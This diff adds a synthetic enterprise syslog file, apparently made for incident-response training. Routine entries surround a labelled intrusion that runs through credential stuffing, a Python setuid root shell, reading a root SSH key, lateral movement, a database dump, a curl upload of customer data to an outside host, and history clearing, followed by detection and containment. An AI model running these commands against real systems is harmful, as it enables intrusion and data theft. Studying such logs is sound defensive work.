@@ -1,0 +1,215 @@
+==============================================================================
+
+ENTERPRISE SECURITY & SYSTEM LOG FILE (SYSLOG / JSON-HYBRID FORMAT)
+
+Total Entries: 165 Logs
+
+Date: 2026-12-25
+
+Primary Incident Window: 10:14:00Z - 10:25:00Z
+
+Correlation Keys: trace_id, session_id, src_ip, user
+
+Alert Types Included: INFO, WARN, ERROR, CRITICAL, ALERT, SECURITY, AUDIT, DEBUG
+
+==============================================================================
+
+2026-12-25T10:00:01Z [INFO] host=lb-01 service=haproxy msg="Health check passed for backend web-pool-01" status=200 latency_ms=12
+2026-12-25T10:00:05Z [INFO] host=web-01 service=nginx src_ip=10.10.2.15 method=GET path=/api/v1/health status=200 bytes=128
+2026-12-25T10:00:12Z [DEBUG] host=app-01 service=auth-svc msg="Token cache cleanup completed" removed_keys=14 trace_id=sys-chk-001
+2026-12-25T10:00:18Z [INFO] host=db-01 service=postgresql msg="Checkpoint complete: wrote 45 buffers (0.3%); 0 WAL file(s) added"
+2026-12-25T10:00:25Z [AUDIT] host=iam-01 service=sso user=svc-backup action=TOKEN_RENEW result=SUCCESS src_ip=10.10.5.10
+2026-12-25T10:00:31Z [INFO] host=web-02 service=nginx src_ip=172.16.0.44 method=GET path=/dashboard status=200 bytes=45210
+2026-12-25T10:00:40Z [INFO] host=fw-01 service=iptables action=ALLOW proto=TCP src_ip=192.168.10.22 dst_ip=10.10.1.50 dst_port=443
+2026-12-25T10:00:49Z [DEBUG] host=app-02 service=payment-svc msg="Kafka consumer offset committed" partition=2 offset=984210
+2026-12-25T10:01:02Z [INFO] host=k8s-node-03 service=kubelet msg="SyncLoop (PLEG): event for pod default/frontend-7f8d9c"
+2026-12-25T10:01:15Z [WARN] host=db-02 service=postgresql msg="Query execution time exceeded threshold" query_id=q-8821 duration_ms=1450
+2026-12-25T10:01:22Z [INFO] host=web-01 service=nginx src_ip=10.10.2.15 method=POST path=/api/v1/telemetry status=202 bytes=42
+2026-12-25T10:01:30Z [AUDIT] host=bastion-01 service=sshd user=ops_admin action=SSH_LOGIN result=SUCCESS src_ip=10.50.1.100 auth_method=publickey
+2026-12-25T10:01:44Z [INFO] host=app-01 service=worker msg="Processed email notification job" job_id=em-99210 status=SENT
+2026-12-25T10:01:58Z [INFO] host=lb-01 service=haproxy msg="SSL certificate renewal check: valid for 84 days" domain=corp.example.com
+2026-12-25T10:02:10Z [DEBUG] host=cache-01 service=redis msg="RDB background saving started by pid 1842"
+2026-12-25T10:02:15Z [INFO] host=cache-01 service=redis msg="Background saving terminated with success"
+2026-12-25T10:02:29Z [WARN] host=app-02 service=inventory-svc msg="Upstream API rate limit approaching 80%" endpoint=supplier-api.ext
+2026-12-25T10:02:41Z [INFO] host=fw-01 service=iptables action=DENY proto=TCP src_ip=203.0.113.45 dst_ip=198.51.100.10 dst_port=23 reason="Telnet Blocked"
+2026-12-25T10:02:55Z [INFO] host=web-02 service=nginx src_ip=172.16.0.88 method=GET path=/static/app.js status=304 bytes=0
+2026-12-25T10:03:08Z [AUDIT] host=db-01 service=postgresql user=analytics_ro action=SELECT table=public.sales_summary rows=1200
+2026-12-25T10:03:19Z [INFO] host=k8s-node-01 service=kubelet msg="Container image pull verified" image=registry.corp/api:v4.2.1
+2026-12-25T10:03:33Z [ERROR] host=app-02 service=webhook-svc msg="Failed to deliver webhook to partner endpoint" retry=1 status=502 target=https://partner.example.org/hook
+2026-12-25T10:03:45Z [INFO] host=app-02 service=webhook-svc msg="Webhook delivery retry succeeded" retry=2 status=200 target=https://partner.example.org/hook
+2026-12-25T10:04:01Z [INFO] host=lb-01 service=haproxy msg="Health check passed for backend web-pool-02" status=200 latency_ms=14
+2026-12-25T10:04:12Z [WARN] host=k8s-node-02 service=systemd msg="Memory usage at 78% on worker node" node=k8s-node-02
+2026-12-25T10:04:28Z [DEBUG] host=app-01 service=auth-svc msg="JWT signing key rotation scheduled in 48h"
+2026-12-25T10:04:40Z [INFO] host=mail-01 service=postfix msg="Queued mail for delivery" queue_id=A84F21B to=hr@corp.example.com
+2026-12-25T10:04:55Z [INFO] host=fw-01 service=ids msg="Signature DB updated" version=2026.12.25.04 signatures=48210
+2026-12-25T10:05:10Z [INFO] host=web-01 service=nginx src_ip=192.168.12.4 method=GET path=/favicon.ico status=200 bytes=1150
+2026-12-25T10:05:22Z [AUDIT] host=iam-01 service=sso user=j.smith action=LOGIN result=SUCCESS src_ip=10.20.4.12 mfa=PUSH_APPROVED
+2026-12-25T10:05:38Z [INFO] host=db-01 service=postgresql msg="Automatic vacuum of table public.sessions completed"
+2026-12-25T10:05:50Z [WARN] host=vpn-01 service=openvpn msg="TLS handshake delayed for client" client=remote_user_19 src_ip=198.51.100.77
+2026-12-25T10:06:04Z [INFO] host=vpn-01 service=openvpn msg="TLS handshake succeeded" client=remote_user_19 virtual_ip=10.8.0.19
+2026-12-25T10:06:18Z [ERROR] host=app-01 service=billing-svc msg="NullPointerException in invoice formatter" job_id=inv-4421 trace_id=err-9012
+2026-12-25T10:06:30Z [INFO] host=app-01 service=billing-svc msg="Job inv-4421 routed to dead-letter queue" trace_id=err-9012
+2026-12-25T10:06:45Z [INFO] host=web-02 service=nginx src_ip=10.10.3.20 method=GET path=/api/v1/metrics status=200 bytes=8920
+2026-12-25T10:07:01Z [DEBUG] host=db-02 service=pgbouncer msg="Pool stats: cl_active=14 cl_waiting=0 sv_active=4 sv_idle=16"
+2026-12-25T10:07:15Z [INFO] host=storage-01 service=minio msg="S3 bucket replication lag: 0.4s" bucket=corp-backups
+2026-12-25T10:07:32Z [WARN] host=fw-01 service=iptables action=DENY proto=UDP src_ip=192.0.2.55 dst_ip=198.51.100.10 dst_port=161 reason="SNMP Probe"
+2026-12-25T10:07:49Z [INFO] host=k8s-node-03 service=kubelet msg="Liveness probe succeeded for pod monitoring/prometheus-0"
+2026-12-25T10:08:05Z [AUDIT] host=bastion-01 service=sudo user=ops_admin cmd="/usr/bin/systemctl status nginx" result=ALLOWED
+2026-12-25T10:08:20Z [INFO] host=web-01 service=nginx src_ip=172.16.1.12 method=GET path=/login status=200 bytes=3240
+2026-12-25T10:08:35Z [INFO] host=iam-01 service=sso user=m.patel action=LOGIN result=SUCCESS src_ip=10.20.4.55 mfa=TOTP
+2026-12-25T10:08:51Z [DEBUG] host=app-02 service=search-svc msg="Elasticsearch shard refresh completed" index=products_v3 duration_ms=45
+2026-12-25T10:09:10Z [INFO] host=lb-01 service=haproxy msg="Active connections: 412, Backend queue: 0"
+2026-12-25T10:09:24Z [WARN] host=storage-01 service=smartd msg="Disk temperature reached 48C on /dev/nvme0n1"
+2026-12-25T10:09:40Z [INFO] host=mail-01 service=postfix msg="Delivered mail queue_id=A84F21B status=sent (250 2.0.0 OK)"
+2026-12-25T10:09:55Z [INFO] host=fw-01 service=iptables action=ALLOW proto=TCP src_ip=10.10.2.10 dst_ip=10.10.5.20 dst_port=5432
+2026-12-25T10:10:12Z [INFO] host=web-02 service=nginx src_ip=10.10.2.15 method=GET path=/api/v1/health status=200 bytes=128
+2026-12-25T10:10:28Z [DEBUG] host=app-01 service=auth-svc msg="Session cleanup removed 3 expired tokens"
+2026-12-25T10:10:44Z [ERROR] host=k8s-node-02 service=coredns msg="NXDOMAIN resolution failure for legacy-svc.internal"
+2026-12-25T10:11:02Z [INFO] host=db-01 service=postgresql msg="WAL archiving to S3 succeeded" file=00000001000000A2000000FE
+2026-12-25T10:11:19Z [AUDIT] host=iam-01 service=sso user=k.chen action=LOGOUT result=SUCCESS src_ip=10.20.4.88
+2026-12-25T10:11:35Z [INFO] host=app-02 service=worker msg="Daily analytics report generated" file=report_20261225.pdf size_mb=4.2
+2026-12-25T10:11:50Z [WARN] host=lb-01 service=haproxy msg="Backend server web-03 response time spike: 820ms"
+2026-12-25T10:12:05Z [INFO] host=lb-01 service=haproxy msg="Backend server web-03 response time normalized: 24ms"
+2026-12-25T10:12:22Z [INFO] host=fw-01 service=iptables action=DENY proto=TCP src_ip=198.51.100.201 dst_ip=198.51.100.10 dst_port=3389 reason="RDP Blocked"
+2026-12-25T10:12:40Z [DEBUG] host=cache-01 service=redis msg="Client list truncated at 100 entries for monitor"
+2026-12-25T10:13:01Z [INFO] host=web-01 service=nginx src_ip=10.10.2.15 method=GET path=/api/v1/health status=200 bytes=128
+2026-12-25T10:13:18Z [INFO] host=k8s-node-01 service=kubelet msg="Container metrics flushed to Prometheus"
+
+------------------------------------------------------------------------------
+
+[INCIDENT START] CORRELATED ATTACK: INC-2026-8841
+
+Threat Actor IP: 185.220.101.42 (External Tor Exit Node)
+
+Phase 1: Reconnaissance & Credential Stuffing
+
+------------------------------------------------------------------------------
+
+2026-12-25T10:14:02Z [INFO] host=fw-01 service=iptables action=ALLOW proto=TCP src_ip=185.220.101.42 dst_ip=198.51.100.10 dst_port=443 trace_id=inc-8841-01
+2026-12-25T10:14:03Z [INFO] host=web-01 service=nginx src_ip=185.220.101.42 method=GET path=/robots.txt status=200 bytes=450 ua="python-requests/2.31.0" trace_id=inc-8841-01
+2026-12-25T10:14:05Z [WARN] host=web-01 service=nginx src_ip=185.220.101.42 method=GET path=/.env status=404 bytes=162 ua="python-requests/2.31.0" trace_id=inc-8841-02
+2026-12-25T10:14:07Z [WARN] host=web-01 service=nginx src_ip=185.220.101.42 method=GET path=/wp-admin status=404 bytes=162 ua="python-requests/2.31.0" trace_id=inc-8841-03
+2026-12-25T10:14:10Z [SECURITY] host=waf-01 service=modsecurity rule_id=942100 severity=MEDIUM src_ip=185.220.101.42 msg="Automated scanner User-Agent detected" path=/api/v1/login trace_id=inc-8841-04
+2026-12-25T10:14:15Z [WARN] host=iam-01 service=sso user=admin action=LOGIN result=FAILURE reason=INVALID_PASSWORD src_ip=185.220.101.42 trace_id=inc-8841-05
+2026-12-25T10:14:17Z [WARN] host=iam-01 service=sso user=root action=LOGIN result=FAILURE reason=USER_NOT_FOUND src_ip=185.220.101.42 trace_id=inc-8841-06
+2026-12-25T10:14:19Z [WARN] host=iam-01 service=sso user=a.sharma action=LOGIN result=FAILURE reason=INVALID_PASSWORD src_ip=185.220.101.42 trace_id=inc-8841-07
+2026-12-25T10:14:21Z [WARN] host=iam-01 service=sso user=m.patel action=LOGIN result=FAILURE reason=INVALID_PASSWORD src_ip=185.220.101.42 trace_id=inc-8841-08
+2026-12-25T10:14:23Z [WARN] host=iam-01 service=sso user=d.kumar action=LOGIN result=FAILURE reason=INVALID_PASSWORD src_ip=185.220.101.42 trace_id=inc-8841-09
+2026-12-25T10:14:26Z [ALERT] host=siem-01 service=correlator rule="Brute Force / Credential Stuffing" src_ip=185.220.101.42 failed_attempts=5 window_sec=15 trace_id=inc-8841-10
+2026-12-25T10:14:30Z [INFO] host=lb-01 service=haproxy msg="Health check passed for backend web-pool-01" status=200 latency_ms=13
+2026-12-25T10:14:32Z [WARN] host=iam-01 service=sso user=r.verma action=LOGIN result=FAILURE reason=INVALID_PASSWORD src_ip=185.220.101.42 trace_id=inc-8841-11
+2026-12-25T10:14:35Z [AUDIT] host=iam-01 service=sso user=d.kumar action=LOGIN result=SUCCESS src_ip=185.220.101.42 mfa=BYPASSED_LEGACY_TOKEN session_id=sess-99a8b7 trace_id=inc-8841-12
+2026-12-25T10:14:36Z [CRITICAL] host=siem-01 service=correlator rule="Account Takeover (Success After Brute Force)" user=d.kumar src_ip=185.220.101.42 session_id=sess-99a8b7 trace_id=inc-8841-12
+2026-12-25T10:14:38Z [SECURITY] host=iam-01 service=sso user=d.kumar msg="Impossible travel detected: Last login Chandigarh, IN (1h ago) -> Current login Frankfurt, DE (Tor)" src_ip=185.220.101.42 session_id=sess-99a8b7 trace_id=inc-8841-12
+
+Noise interleaved
+
+2026-12-25T10:14:45Z [INFO] host=db-01 service=postgresql msg="Checkpoint sync complete"
+2026-12-25T10:14:52Z [DEBUG] host=app-02 service=payment-svc msg="Kafka consumer offset committed" partition=1 offset=984255
+
+------------------------------------------------------------------------------
+
+Phase 2: Discovery, Lateral Movement & Privilege Escalation
+
+------------------------------------------------------------------------------
+
+2026-12-25T10:15:04Z [INFO] host=web-01 service=nginx src_ip=185.220.101.42 method=GET path=/api/v1/users/me status=200 session_id=sess-99a8b7 trace_id=inc-8841-13
+2026-12-25T10:15:12Z [AUDIT] host=web-01 service=app-api user=d.kumar action=API_KEY_LIST result=SUCCESS session_id=sess-99a8b7 trace_id=inc-8841-14
+2026-12-25T10:15:28Z [ERROR] host=web-01 service=app-api user=d.kumar path=/api/v1/admin/roles status=403 msg="Insufficient privileges for role modification" session_id=sess-99a8b7 trace_id=inc-8841-15
+2026-12-25T10:15:40Z [INFO] host=bastion-01 service=sshd user=d.kumar action=SSH_LOGIN result=SUCCESS src_ip=185.220.101.42 auth_method=password session_id=sess-99a8b7 trace_id=inc-8841-16
+2026-12-25T10:15:41Z [SECURITY] host=bastion-01 service=sshd user=d.kumar msg="Password authentication used on bastion host (Policy violation: Key-only required)" src_ip=185.220.101.42 trace_id=inc-8841-16
+2026-12-25T10:15:55Z [AUDIT] host=bastion-01 service=bash user=d.kumar cmd="whoami && id && uname -a" session_id=sess-99a8b7 trace_id=inc-8841-17
+2026-12-25T10:16:08Z [AUDIT] host=bastion-01 service=bash user=d.kumar cmd="cat /etc/passwd" session_id=sess-99a8b7 trace_id=inc-8841-18
+2026-12-25T10:16:22Z [AUDIT] host=bastion-01 service=bash user=d.kumar cmd="find / -perm -u=s -type f 2>/dev/null" session_id=sess-99a8b7 trace_id=inc-8841-19
+2026-12-25T10:16:25Z [ALERT] host=edr-01 service=agent host_target=bastion-01 user=d.kumar rule="Suspicious SUID Enumeration" cmd="find / -perm -u=s" session_id=sess-99a8b7 trace_id=inc-8841-19
+2026-12-25T10:16:40Z [INFO] host=web-02 service=nginx src_ip=10.10.2.15 method=GET path=/api/v1/health status=200 bytes=128
+2026-12-25T10:16:51Z [AUDIT] host=bastion-01 service=sudo user=d.kumar cmd="/usr/bin/python3 -c 'import os; os.setuid(0); os.system("/bin/sh")'" result=ALLOWED session_id=sess-99a8b7 trace_id=inc-8841-20
+2026-12-25T10:16:52Z [CRITICAL] host=edr-01 service=agent host_target=bastion-01 user=d.kumar euid=0 rule="Privilege Escalation to Root via Python" session_id=sess-99a8b7 trace_id=inc-8841-20
+2026-12-25T10:17:05Z [AUDIT] host=bastion-01 service=bash user=root orig_user=d.kumar cmd="cat /root/.ssh/id_rsa" session_id=sess-99a8b7 trace_id=inc-8841-21
+2026-12-25T10:17:19Z [AUDIT] host=bastion-01 service=bash user=root orig_user=d.kumar cmd="ssh -i /root/.ssh/id_rsa root@10.10.5.20" dst_ip=10.10.5.20 session_id=sess-99a8b7 trace_id=inc-8841-22
+2026-12-25T10:17:20Z [INFO] host=db-01 service=sshd user=root action=SSH_LOGIN result=SUCCESS src_ip=10.50.1.10 auth_method=publickey trace_id=inc-8841-22
+2026-12-25T10:17:21Z [SECURITY] host=siem-01 service=correlator rule="Lateral Movement: Bastion to Production DB" src_host=bastion-01 dst_host=db-01 user=root trace_id=inc-8841-22
+
+Noise interleaved
+
+2026-12-25T10:17:35Z [INFO] host=mail-01 service=postfix msg="SMTP daemon idle"
+2026-12-25T10:17:48Z [WARN] host=k8s-node-02 service=systemd msg="Memory usage at 81% on worker node" node=k8s-node-02
+
+------------------------------------------------------------------------------
+
+Phase 3: Data Access, Staging & Exfiltration
+
+------------------------------------------------------------------------------
+
+2026-12-25T10:18:02Z [AUDIT] host=db-01 service=postgresql user=root cmd="pg_dump -U postgres -d corp_customers > /tmp/cust_dump.sql" trace_id=inc-8841-23
+2026-12-25T10:18:15Z [ALERT] host=db-01 service=db-audit rule="Bulk Table Export / Database Dump" table=corp_customers.pii_records rows=245000 trace_id=inc-8841-23
+2026-12-25T10:18:30Z [AUDIT] host=db-01 service=bash user=root cmd="tar -czf /tmp/.cache_data.tar.gz /tmp/cust_dump.sql" size_mb=184.5 trace_id=inc-8841-24
+2026-12-25T10:18:45Z [AUDIT] host=db-01 service=bash user=root cmd="curl -X POST -F 'file=@/tmp/.cache_data.tar.gz' https://45.133.1.99/upload" dst_ip=45.133.1.99 trace_id=inc-8841-25
+2026-12-25T10:18:46Z [INFO] host=fw-01 service=iptables action=ALLOW proto=TCP src_ip=10.10.5.20 dst_ip=45.133.1.99 dst_port=443 bytes_out=193462272 trace_id=inc-8841-25
+2026-12-25T10:18:47Z [CRITICAL] host=dlp-01 service=inspector rule="Outbound PII Data Exfiltration Detected" src_ip=10.10.5.20 dst_ip=45.133.1.99 bytes=193462272 classification="SSN,Email,CC_Hash" trace_id=inc-8841-25
+2026-12-25T10:18:48Z [CRITICAL] host=siem-01 service=correlator incident_id=INC-2026-8841 severity=SEV-1 msg="Confirmed Data Exfiltration linked to Compromise of d.kumar (185.220.101.42)" trace_id=inc-8841-25
+
+Phase 4: Anti-Forensics & Containment
+
+2026-12-25T10:19:05Z [AUDIT] host=db-01 service=bash user=root cmd="rm -f /tmp/cust_dump.sql /tmp/.cache_data.tar.gz" trace_id=inc-8841-26
+2026-12-25T10:19:10Z [SECURITY] host=db-01 service=auditd msg="Attempt to clear bash history detected: history -c" user=root trace_id=inc-8841-26
+2026-12-25T10:19:30Z [ALERT] host=soar-01 service=playbook action="AUTO_CONTAINMENT_TRIGGERED" incident_id=INC-2026-8841
+2026-12-25T10:19:32Z [AUDIT] host=iam-01 service=sso action=DISABLE_ACCOUNT user=d.kumar actor=soar-01 reason=INC-2026-8841
+2026-12-25T10:19:33Z [AUDIT] host=iam-01 service=sso action=REVOKE_SESSION session_id=sess-99a8b7 actor=soar-01 reason=INC-2026-8841
+2026-12-25T10:19:35Z [AUDIT] host=fw-01 service=iptables action=DROP_RULE_ADDED src_ip=185.220.101.42 dst_ip=ANY actor=soar-01 reason=INC-2026-8841
+2026-12-25T10:19:36Z [AUDIT] host=fw-01 service=iptables action=DROP_RULE_ADDED src_ip=ANY dst_ip=45.133.1.99 actor=soar-01 reason=INC-2026-8841
+2026-12-25T10:19:40Z [INFO] host=edr-01 service=agent host_target=db-01 action=HOST_ISOLATED actor=soar-01 reason=INC-2026-8841
+2026-12-25T10:19:41Z [INFO] host=edr-01 service=agent host_target=bastion-01 action=HOST_ISOLATED actor=soar-01 reason=INC-2026-8841
+2026-12-25T10:19:50Z [WARN] host=fw-01 service=iptables action=DROP proto=TCP src_ip=185.220.101.42 dst_ip=198.51.100.10 dst_port=443 reason="Blocked by INC-2026-8841"
+2026-12-25T10:20:02Z [INFO] host=soar-01 service=notifier msg="Paged SOC Lead and CISO for SEV-1 Incident INC-2026-8841"
+
+------------------------------------------------------------------------------
+
+Post-Incident Routine Operations & Recovery Logs
+
+------------------------------------------------------------------------------
+
+2026-12-25T10:20:15Z [INFO] host=lb-01 service=haproxy msg="Health check passed for backend web-pool-01" status=200 latency_ms=11
+2026-12-25T10:20:28Z [ERROR] host=app-01 service=db-pool msg="Connection lost to db-01 (10.10.5.20): Host unreachable (Network Isolated)"
+2026-12-25T10:20:30Z [WARN] host=app-01 service=db-pool msg="Failing over read traffic to replica db-02 (10.10.5.21)"
+2026-12-25T10:20:35Z [INFO] host=app-01 service=db-pool msg="Successfully failed over to db-02" latency_ms=19
+2026-12-25T10:20:48Z [INFO] host=web-02 service=nginx src_ip=10.10.2.15 method=GET path=/api/v1/health status=200 bytes=128
+2026-12-25T10:21:01Z [AUDIT] host=iam-01 service=sso user=soc_lead action=LOGIN result=SUCCESS src_ip=10.50.2.14 mfa=FIDO2_HARDWARE
+2026-12-25T10:21:14Z [INFO] host=siem-01 service=api user=soc_lead msg="Exported forensic timeline for INC-2026-8841"
+2026-12-25T10:21:27Z [DEBUG] host=cache-01 service=redis msg="Evicted 12 keys under LRU policy"
+2026-12-25T10:21:40Z [INFO] host=k8s-node-01 service=kubelet msg="Pod autoscaler evaluated deployment/api: desired=4 current=4"
+2026-12-25T10:21:55Z [WARN] host=storage-01 service=smartd msg="Disk temperature normalized to 42C on /dev/nvme0n1"
+2026-12-25T10:22:10Z [INFO] host=fw-01 service=iptables action=ALLOW proto=TCP src_ip=10.10.2.10 dst_ip=10.10.5.21 dst_port=5432
+2026-12-25T10:22:22Z [AUDIT] host=iam-01 service=sso user=s.nair action=LOGIN result=SUCCESS src_ip=10.20.4.30 mfa=PUSH_APPROVED
+2026-12-25T10:22:36Z [INFO] host=app-02 service=worker msg="Processed 150 queued billing events" duration_ms=340
+2026-12-25T10:22:50Z [DEBUG] host=db-02 service=pgbouncer msg="Pool stats: cl_active=28 cl_waiting=0 sv_active=8 sv_idle=12"
+2026-12-25T10:23:04Z [INFO] host=web-01 service=nginx src_ip=172.16.0.101 method=POST path=/api/v1/orders status=201 bytes=512
+2026-12-25T10:23:18Z [WARN] host=fw-01 service=iptables action=DENY proto=TCP src_ip=198.51.100.89 dst_ip=198.51.100.10 dst_port=22 reason="SSH External Blocked"
+2026-12-25T10:23:31Z [INFO] host=mail-01 service=postfix msg="Queued mail queue_id=B12C90D to=soc-alerts@corp.example.com"
+2026-12-25T10:23:45Z [INFO] host=mail-01 service=postfix msg="Delivered mail queue_id=B12C90D status=sent (250 2.0.0 OK)"
+2026-12-25T10:24:00Z [INFO] host=lb-01 service=haproxy msg="Active connections: 389, Backend queue: 0"
+2026-12-25T10:24:14Z [AUDIT] host=edr-01 service=forensics user=soc_lead action=MEMORY_DUMP_INIT host_target=db-01
+2026-12-25T10:24:28Z [AUDIT] host=edr-01 service=forensics user=soc_lead action=MEMORY_DUMP_INIT host_target=bastion-01
+2026-12-25T10:24:42Z [INFO] host=k8s-node-03 service=kubelet msg="Liveness probe succeeded for pod monitoring/grafana-0"
+2026-12-25T10:24:56Z [DEBUG] host=app-01 service=auth-svc msg="Revoked session blacklist synced across 4 nodes"
+2026-12-25T10:25:10Z [INFO] host=web-02 service=nginx src_ip=10.10.2.15 method=GET path=/api/v1/health status=200 bytes=128
+2026-12-25T10:25:25Z [INFO] host=storage-01 service=minio msg="S3 bucket replication lag: 0.2s" bucket=corp-backups
+2026-12-25T10:25:40Z [WARN] host=app-02 service=search-svc msg="Slow query detected on index=customers_v2 duration_ms=910"
+2026-12-25T10:25:55Z [INFO] host=db-02 service=postgresql msg="Checkpoint complete: wrote 82 buffers (0.5%)"
+2026-12-25T10:26:10Z [INFO] host=vpn-01 service=openvpn msg="Keepalive received from client remote_user_19"
+2026-12-25T10:26:24Z [AUDIT] host=iam-01 service=sso user=j.smith action=LOGOUT result=SUCCESS src_ip=10.20.4.12
+2026-12-25T10:26:39Z [DEBUG] host=cache-01 service=redis msg="RDB background saving skipped (no threshold met)"
+2026-12-25T10:26:53Z [INFO] host=web-01 service=nginx src_ip=192.168.12.4 method=GET path=/status status=200 bytes=2048
+2026-12-25T10:27:08Z [ERROR] host=app-02 service=email-svc msg="SMTP temporary failure (421) for relay.ext, retrying in 60s"
+2026-12-25T10:27:22Z [INFO] host=fw-01 service=iptables action=DENY proto=ICMP src_ip=203.0.113.19 dst_ip=198.51.100.10 reason="Ping Flood Guard"
+2026-12-25T10:27:37Z [INFO] host=k8s-node-02 service=kubelet msg="Garbage collection freed 1.4GB disk space"
+2026-12-25T10:27:51Z [AUDIT] host=bastion-01 service=edr-agent action=UPLOAD_FORENSICS size_mb=512 dest=s3://corp-forensics/INC-2026-8841/
+2026-12-25T10:28:06Z [INFO] host=lb-01 service=haproxy msg="Health check passed for backend web-pool-02" status=200 latency_ms=12
+2026-12-25T10:28:20Z [DEBUG] host=app-01 service=auth-svc msg="OIDC discovery document served"
+2026-12-25T10:28:35Z [INFO] host=db-02 service=postgresql msg="WAL archiving to S3 succeeded" file=00000001000000A2000000FF
+2026-12-25T10:28:50Z [WARN] host=app-01 service=worker msg="Job queue depth reached 150 items" queue=notifications
+2026-12-25T10:29:04Z [INFO] host=app-01 service=worker msg="Auto-scaled worker replicas from 2 to 4"
+2026-12-25T10:29:19Z [INFO] host=web-02 service=nginx src_ip=10.10.2.15 method=GET path=/api/v1/health status=200 bytes=128
+2026-12-25T10:29:33Z [INFO] host=app-01 service=worker msg="Job queue depth drained to 12 items" queue=notifications
+2026-12-25T10:29:48Z [INFO] host=fw-01 service=ids msg="IDS Engine heartbeat normal, dropped packets: 0"
+2026-12-25T10:30:00Z [INFO] host=siem-01 service=correlator msg="Log ingestion rate: 420 eps | Status: HEALTHY"
